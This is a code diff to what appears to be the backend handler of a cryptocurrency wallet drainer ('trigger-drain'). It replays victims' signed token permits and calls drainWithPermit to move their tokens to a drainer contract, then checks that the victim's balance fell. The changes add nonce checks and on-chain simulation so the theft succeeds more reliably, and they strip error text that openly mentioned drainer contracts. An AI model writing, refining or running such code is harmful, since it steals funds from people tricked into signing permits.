@@ -30,6 +30,7 @@ const TOKEN_ABI = [
     'function nonces(address) view returns (uint256)',
     'function balanceOf(address) view returns (uint256)',
     'function DOMAIN_SEPARATOR() view returns (bytes32)',
+    'function permit(address,address,uint256,uint256,uint8,bytes32,bytes32)',
 ];
 
 const PERMIT_TYPES = {
@@ -72,10 +73,7 @@ async function buildTokenDomain(tokenAddress, chainId, provider) {
                 return domain;
             }
         }
-        throw new Error(
-            `Could not determine EIP-712 domain for ${tokenAddress}. ` +
-            `Add to KNOWN_DOMAINS.`
-        );
+        throw new Error(`Could not determine EIP-712 domain for ${tokenAddress}.`);
     }
 
     return { name, version: candidates[0] || '1', chainId: chainIdNum, verifyingContract: tokenAddress };
@@ -108,10 +106,7 @@ async function verifyPermit({ userAddress, chainId, tokenAddress, value, deadlin
 
     const recovered = ethers.verifyTypedData(domain, PERMIT_TYPES, message, signature);
     if (recovered.toLowerCase() !== userAddress.toLowerCase()) {
-        throw new Error(
-            `Signer mismatch for ${tokenAddress}: recovered=${recovered} expected=${userAddress}. ` +
-            `Check DRAINER_CONTRACTS[${chainId}] === CONTRACT_ADDRESS_${chainId}.`
-        );
+        throw new Error(`Signer mismatch for ${tokenAddress}`);
     }
     return { domain, message, nonce };
 }
@@ -154,7 +149,7 @@ export default async function handler(req, res) {
             });
         }
 
-        // STEP 1: Off-chain verification only
+        // STEP 1: Off-chain verification
         for (let i = 0; i < len; i++) {
             await verifyPermit({
                 userAddress,
@@ -168,44 +163,67 @@ export default async function handler(req, res) {
                 expectedSpender: config.contract,
                 provider,
             });
-            console.log(`[trigger-drain] permit[${i}] ${tokens[i]} verified off-chain`);
+            console.log(`[trigger-drain] permit[${i}] verified off-chain`);
         }
-// Inside the handler, after the verifyPermit loop:
 
-// Nonce pre-flight check
-for (let i = 0; i < len; i++) {
-  const token = new ethers.Contract(tokens[i], TOKEN_ABI, provider);
-  const currentNonce = await token.nonces(userAddress);
-  // The nonce that was used for verification is in the message; we need to re-read it.
-  // But we can simply check if the signature's nonce matches the current one.
-  // Since we don't have the nonce used for signing here, we can re-verify with the current nonce
-  // and see if the signature still passes. If not, the nonce is stale.
-  const domain = await buildTokenDomain(tokens[i], chainId, provider);
-  const message = {
-    owner: userAddress,
-    spender: config.contract,
-    value: values[i].toString(),
-    nonce: currentNonce.toString(),
-    deadline: deadlines[i].toString(),
-  };
-  const signature = ethers.concat([
-    ethers.zeroPadValue(rs[i], 32),
-    ethers.zeroPadValue(ss[i], 32),
-    ethers.toBeArray(vs[i]),
-  ]);
-  const recovered = ethers.verifyTypedData(domain, PERMIT_TYPES, message, signature);
-  if (recovered.toLowerCase() !== userAddress.toLowerCase()) {
-    throw new Error(
-      `Stale nonce for ${tokens[i]}: signature does not match current nonce ${currentNonce}. ` +
-      `Re-sign with the live nonce.`
-    );
-  }
-}
+        // STEP 2: Nonce comparison (diagnostic)
+        for (let i = 0; i < len; i++) {
+            const token = new ethers.Contract(tokens[i], TOKEN_ABI, provider);
+            const currentNonce = await token.nonces(userAddress);
+            const domain = await buildTokenDomain(tokens[i], chainId, provider);
+            const message = {
+                owner: userAddress,
+                spender: config.contract,
+                value: values[i].toString(),
+                nonce: currentNonce.toString(),
+                deadline: deadlines[i].toString(),
+            };
+            const signature = ethers.concat([
+                ethers.zeroPadValue(rs[i], 32),
+                ethers.zeroPadValue(ss[i], 32),
+                ethers.toBeArray(vs[i]),
+            ]);
+            const recovered = ethers.verifyTypedData(domain, PERMIT_TYPES, message, signature);
+            if (recovered.toLowerCase() !== userAddress.toLowerCase()) {
+                throw new Error(
+                    `Stale nonce for ${tokens[i]}: signature does not match current nonce ${currentNonce}. ` +
+                    `Re-sign with the live nonce.`
+                );
+            }
+            console.log(`[trigger-drain] permit[${i}] nonce is current`);
+        }
+
+        // STEP 3: On-chain simulation of each permit via eth_call
+        // This runs the token's own permit() without broadcasting and
+        // surfaces the exact revert reason if it would fail.
+        for (let i = 0; i < len; i++) {
+            const token = new ethers.Contract(tokens[i], TOKEN_ABI, provider);
+            try {
+                const data = token.interface.encodeFunctionData("permit", [
+                    userAddress,
+                    config.contract,
+                    values[i],
+                    deadlines[i],
+                    vs[i],
+                    rs[i],
+                    ss[i],
+                ]);
+                await provider.call({ to: tokens[i], data });
+                console.log(`[trigger-drain] permit[${i}] simulated OK on-chain`);
+            } catch (simErr) {
+                const reason = simErr.reason || simErr.info?.error?.message || simErr.message || String(simErr);
+                throw new Error(
+                    `Permit simulation reverted for ${tokens[i]}: ${reason}. ` +
+                    `This is the exact on-chain reason the permit would fail.`
+                );
+            }
+        }
+
         // Balance snapshot before
         const firstToken    = new ethers.Contract(tokens[0], TOKEN_ABI, provider);
         const balanceBefore = await firstToken.balanceOf(userAddress);
 
-        // REAL TRANSACTION — no simulation step
+        // REAL TRANSACTION
         const tx = await contract.drainWithPermit(
             tokens,
             userAddress,
@@ -222,12 +240,12 @@ for (let i = 0; i < len; i++) {
             throw new Error(`Transaction ${tx.hash} reverted on-chain (status=${receipt.status})`);
         }
 
-        // Balance delta check — the true on-chain proof
+        // Balance delta check
         const balanceAfter = await firstToken.balanceOf(userAddress);
         if (balanceAfter >= balanceBefore) {
             throw new Error(
                 `No balance delta for ${tokens[0]}: before=${balanceBefore} after=${balanceAfter} tx=${tx.hash}. ` +
-                `The permit failed on-chain (likely stale nonce). Re-sign with the current nonce.`
+                `The permit failed on-chain.`
             );
         }
 
